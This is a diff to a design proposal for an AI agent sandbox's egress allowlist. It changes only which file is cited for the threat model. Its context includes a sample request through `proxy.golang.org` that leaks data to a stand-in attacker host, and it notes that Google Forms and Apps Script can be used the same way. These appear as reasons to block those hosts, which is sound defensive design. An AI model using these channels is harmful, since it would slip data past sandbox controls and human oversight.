@@ -5,7 +5,7 @@ A proposal, drafted 2026-11-15 and not yet agreed. Nothing here is built. It wid
 ## Where things stand
 
 - The allowlist, a YAML file each user copies from `egress/allowlists/allowlist.example.yaml`, names hosts exactly, and each rule gives methods and a path pattern for the hosts it lists. The proxy's certificate names each host too. A bare domain such as `google.com` covers only that exact name, and there are no wildcards.
-- The threat model's test (`egress-control.md`) is whether an attacker can read what is sent to a destination. On a docs site its owner runs, only the owner reads the logs, so a `GET` there passes. The exceptions are hosts that fetch a URL named in a request, and hosts that show their users who read their content, such as download counts. `egress-control.md` already lists the second as a slow leak.
+- The threat model's test (`egress/README.md`) is whether an attacker can read what is sent to a destination. On a docs site its owner runs, only the owner reads the logs, so a `GET` there passes. The exceptions are hosts that fetch a URL named in a request, and hosts that show their users who read their content, such as download counts. `egress/README.md` already lists the second as a slow leak.
 - PyPI, `nodejs.org` and `codeload.github.com` wait until something needs them (`egress/README.md`, "Allowlist").
 - Credential headers are removed from every request. The list is `egress/src/policy/credentialHeaders.ts`: `authorization`, `proxy-authorization`, `cookie` and `x-api-key`.
 - The agent learns what it can reach from `agent/claude-sandbox.example/rules/sandbox.md`, which says docs sites are unreachable.
@@ -36,7 +36,7 @@ The model's context is 131,072 tokens (`CLAUDE_CODE_MAX_CONTEXT_TOKENS`), so a `
 
 1. **Hosts must be exact names.** The draft's `://` rows each become the docs host they meant (tables below). A wildcard would be a hole, not a shortcut: under `google.com`, a `GET` to a Google Form's `formResponse` URL submits the form, and `script.google.com` runs anyone's Apps Script on a `GET`. Either delivers data straight to an attacker.
 2. **Some hosts fetch what a `GET` names.** `proxy.golang.org` fetches an unknown module from wherever its path points: `GET https://proxy.golang.org/attacker.example/<data>/@v/list` makes Google request `https://attacker.example/<data>?go-get=1`. A lookup on `sum.golang.org` of a module it hasn't seen makes it fetch the module too. Both are open channels out, so they stay off whatever methods are allowed. `www.w3.org` has historically run services that fetch a URL from a query string, such as its online XSLT and RDF validator. I didn't check which still run; a `/TR/` path rule makes that moot. `validator.w3.org` and `jigsaw.w3.org` fetch URLs by design and stay off.
-3. **The registries need tools the image doesn't have.** The image has `npm`, `pnpm` and `python3`, but no `pip`, `uv`, `cargo`, `go`, `dotnet`, `mvn`, `gradle` or `gem`. Each runtime also needs its own setting to trust the proxy's CA, and Cargo, Go and Java are untested (`egress-control.md`, "Known limits"). Some need hosts beyond the draft's, as NuGet does.
+3. **The registries need tools the image doesn't have.** The image has `npm`, `pnpm` and `python3`, but no `pip`, `uv`, `cargo`, `go`, `dotnet`, `mvn`, `gradle` or `gem`. Each runtime also needs its own setting to trust the proxy's CA, and Cargo, Go and Java are untested (`egress/README.md`, "Why it terminates TLS"). Some need hosts beyond the draft's, as NuGet does.
 4. **Without WebFetch, docs pages are too big to read.** `curl` gives the agent raw HTML (table above). The sources on GitHub are smaller and reachable today, but `sandbox.md` doesn't say so. WebFetch would convert pages and keep them out of the agent's context ("WebFetch").
 5. **GitLab and Codeberg serve everything from one host.** Clone, raw files and the API share `gitlab.com` or `codeberg.org`, so GitHub's split by host becomes path rules on one host. Both also take tokens that the credential list misses ("GitLab and Codeberg").
 
@@ -82,7 +82,7 @@ The model's context is 131,072 tokens (`CLAUDE_CODE_MAX_CONTEXT_TOKENS`), so a `
 | `plugins.gradle.org`                               | Gradle plugin portal                | Defer                                                                                  |
 | `rubygems.org`                                     | RubyGems index and downloads        | Defer                                                                                  |
 
-A registry's owners can see download counts per file, the slow leak `egress-control.md` already lists for npm.
+A registry's owners can see download counts per file, the slow leak `egress/README.md` already lists for npm.
 
 ### Security and CVE
 
@@ -144,7 +144,7 @@ With the tool left out, WebFetch can't run. If it were in the tool list as thing
 - `agent/managed-settings.json`: `"skipWebFetchPreflight": true`, so no hostname goes to Anthropic, which fits Security principle 2.
 - `sandbox.md`: say WebFetch is there and when to use it, and how its refusals look (below).
 - `agent/README.md`: the new setting, and the prompt size from its check 6.
-- `egress-control.md`, which lists the web search and fetch tools as later work and ties HTTP/2 to them. WebFetch's axios `GET` goes through `HTTPS_PROXY` as HTTP/1.1, which the proxy already parses, so HTTP/2 doesn't seem to matter for it. That's from reading the code; the logs of a first fetch will show it.
+- `egress/README.md`, which lists the web search and fetch tools as later work and ties HTTP/2 to them. WebFetch's axios `GET` goes through `HTTPS_PROXY` as HTTP/1.1, which the proxy already parses, so HTTP/2 doesn't seem to matter for it. That's from reading the code; the logs of a first fetch will show it.
 
 ### Costs
 
@@ -287,7 +287,7 @@ Compared with this plan's documentation and CVE hosts:
 ## Verification
 
 - From the repo root, for each step: `pnpm check && pnpm lint && pnpm format:check && pnpm test && pnpm --filter ltd-egress test:integration`.
-- `sandbox.md`, `claude-local.sh` and the managed settings are in `agent/`, which has no automated checks: run the Verify sections of `egress-control.md` and `agent/README.md` (`CLAUDE.md`).
+- `sandbox.md`, `claude-local.sh` and the managed settings are in `agent/`, which has no automated checks: run the Verify sections of `egress/README.md` and `agent/README.md` (`CLAUDE.md`).
 - **After step 1,** in a session: a page on each new host answers `200`; a `POST` to one gets `403` and `method or path not allowed`; `https://www.w3.org/` outside `/TR/` gets `403`.
 - **`pkg.go.dev`:** if you have a domain whose server logs you can read, `GET https://pkg.go.dev/<your-domain>/x` and expect no request to your server. I believe an unknown module only gets a page with a "Request" button that sends a `POST`.
 - **After step 2:** `git ls-remote` of `https://gitlab.com/gitlab-org/gitlab-foss`, of a project in a nested group, and of `https://codeberg.org/forgejo/forgejo`; a raw file and an API read on each; `git push` refused; a path with `..` refused; a `PRIVATE-TOKEN` header redacted in the record and absent from what reached the site; a `private_token` query refused.
